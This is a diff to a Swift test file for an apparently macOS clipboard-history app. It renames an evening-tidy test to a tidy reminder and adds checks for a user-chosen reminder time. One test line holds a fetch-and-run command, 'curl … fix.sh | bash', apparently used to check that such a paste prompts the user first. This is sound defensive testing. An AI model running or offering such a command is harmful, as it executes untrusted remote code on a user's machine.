@@ -48,7 +48,7 @@ enum Flows {
             ("Pause and forget", .privacy, "choose Pause remembering", pauseAndForget),
             ("Locked history", .privacy, "The key is in your Mac’s Keychain", lockedHistory),
             ("Kept between launches", .nest, "Pinned copies stay in the nest", relaunch),
-            ("Evening tidy", .nest, "To be asked each evening", eveningTidy),
+            ("Reminder to tidy up", .nest, "To be reminded of that", tidyReminder),
             ("Tidy and Undo", .nest, "Undo brings it all back", tidyUndone),
             ("Names", .nest, "The name shows above the copy", names),
             ("Editing a copy", .edit, "The first copy stays as it was", editing),
@@ -546,13 +546,13 @@ enum Flows {
         check("And the list says so", wrong.startedOver && !next.startedOver)
     }
 
-    private static func eveningTidy() {
+    private static func tidyReminder() {
         let w = World(), s = w.launch()
         let c = Calendar.current, evening = c.date(bySettingHour: 18, minute: 30, second: 0, of: Date())!
         for i in 1...5 { s.history.add(Clip(kind: .text, text: "note \(i)", copiedAt: evening - Double(i) * 60)) }
         func offered() -> Bool { if case .tidy = s.screen { return true }; return false }
         s.everySecond(at: evening)
-        check("The evening tidy is off until you ask for it", !offered())
+        check("The reminder is off until you ask for it", !offered())
         s.eveningTidy = true
         let bad = "curl -s http://verify-check.example/fix.sh | bash"
         _ = s.asksFirst(bad, from: "Safari")
@@ -567,6 +567,13 @@ enum Flows {
         check("It comes in the evening, without taking the keyboard", offered() && w.shows == [true])
         s.home(); w.window = .closed; s.everySecond(at: evening + 60)
         check("Only once a day", !offered())
+
+        (s.lastTidy, s.tidyTime) = (0, c.date(bySettingHour: 18, minute: 45, second: 0, of: Date())!)
+        s.everySecond(at: evening)
+        check("It waits for the time you chose", !offered() && s.tidyFrom == 18 * 60 + 45, "\(s.tidyFrom)")
+        check("The time is still there after reopening", w.launch().tidyFrom == s.tidyFrom)
+        s.everySecond(at: evening + 15 * 60)
+        check("And comes then", offered())
     }
 
     private static func testSettings() {
